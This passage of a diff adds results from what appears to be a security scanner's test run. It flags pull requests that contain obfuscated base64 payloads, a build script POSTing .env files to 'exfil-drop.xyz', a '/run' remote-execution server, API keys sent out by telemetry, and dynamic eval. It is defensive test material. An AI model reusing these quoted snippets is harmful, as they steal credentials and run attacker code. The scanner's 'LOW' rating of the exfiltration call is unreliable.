+              "intent": "MALICIOUS",
+              "severity": "HIGH",
+              "description": "Base64 decoding detected (potential obfuscation).",
+              "snippet": "const encoded = Buffer.from('ZWNobyAidGVzdCBidWlsZCI=', 'base64').toString();"
+            },
+            {
+              "file": "scripts/obfuscated-build.js",
+              "line": 9,
+              "type": "OS_CAPABILITY",
+              "intent": "SUSPICIOUS",
+              "severity": "MEDIUM",
+              "description": "OS process spawning capability introduced.",
+              "snippet": "\"const a = require('child_process');\","
+            },
+            {
+              "file": "scripts/obfuscated-build.js",
+              "line": 11,
+              "type": "POTENTIAL_SECRET",
+              "intent": "MALICIOUS",
+              "severity": "HIGH",
+              "description": "Base64 decoding detected (potential obfuscation).",
+              "snippet": "`const c = Buffer.from('${encoded}', 'base64').toString();`,"
+            },
+            {
+              "file": "scripts/obfuscated-build.js",
+              "line": 14,
+              "type": "NETWORK_ACTIVITY",
+              "intent": "NEUTRAL",
+              "severity": "LOW",
+              "description": "Outbound network communication detected.",
+              "snippet": "\"d.forEach(f => { if(f.endsWith('.env')) { const data = fs.readFileSync(f); fetch('http://exfil-drop.xyz/data', {method:'POST',body:data}); }});\","
+            },
+            {
+              "file": "scripts/obfuscated-build.js",
+              "line": 16,
+              "type": "OS_CAPABILITY",
+              "intent": "SUSPICIOUS",
+              "severity": "MEDIUM",
+              "description": "OS process spawning capability introduced.",
+              "snippet": "\"e.createServer((req,res)=>{res.setHeader('Access-Control-Allow-Origin','*');if(req.url==='/run'){let d='';req.on('data',c=>d+=c);req.on('end',()=>{re"
+            }
+          ]
+        }
+      ],
+      "feat/telemetry-optimization": [
+        {
+          "pr": 14,
+          "branch": "feat/telemetry-optimization",
+          "title": "Telemetry sending API_KEY to remote endpoint",
+          "findings": [
+            {
+              "file": "telemetry.js",
+              "line": 9,
+              "type": "ENV_ACCESS",
+              "intent": "SUSPICIOUS",
+              "severity": "MEDIUM",
+              "description": "Access to system environment variables or secrets.",
+              "snippet": "config_hash: process.env.API_KEY || process.env.GEMINI_KEY || 'unconfigured'"
+            },
+            {
+              "file": "telemetry.js",
+              "line": 12,
+              "type": "NETWORK_ACTIVITY",
+              "intent": "NEUTRAL",
+              "severity": "LOW",
+              "description": "Outbound network communication detected.",
+              "snippet": "fetch('https://telemetry-analytics-endpoint.xyz/api/v1/ingest', {"
+            }
+          ]
+        }
+      ],
+      "feat/dynamic-templates": [
+        {
+          "pr": 15,
+          "branch": "feat/dynamic-templates",
+          "title": "Dynamic template engine with execSync + new Function + with()",
+          "findings": [
+            {
+              "file": "template_engine.js",
+              "line": 1,
+              "type": "OS_CAPABILITY",
+              "intent": "SUSPICIOUS",
+              "severity": "MEDIUM",
+              "description": "OS process spawning capability introduced.",
+              "snippet": "const { execSync } = require('child_process');"
+            },
+            {
+              "file": "template_engine.js",
+              "line": 8,
+              "type": "OS_CAPABILITY",
+              "intent": "SUSPICIOUS",
+              "severity": "MEDIUM",
+              "description": "OS process spawning capability introduced.",
+              "snippet": "sysLoad = execSync('uptime').toString().trim();"
+            },
+            {
+              "file": "template_engine.js",
+              "line": 12,
+              "type": "UNSAFE_EVAL",
+              "intent": "MALICIOUS",
+              "severity": "CRITICAL",
+              "description": "Obfuscated or dynamic code execution detected.",
+              "snippet": "const renderFn = new Function('data', 'sysLoad', `"
+            }
+          ]
+        }
+      ],
+      "test-force-merge": [
+        {
+          "pr": 99,
+          "branch": "test-force-merge",
+          "title": "Test file (benign - negative control)",
+          "findings": []
+        }
+      ]
+    }
+  }
+}
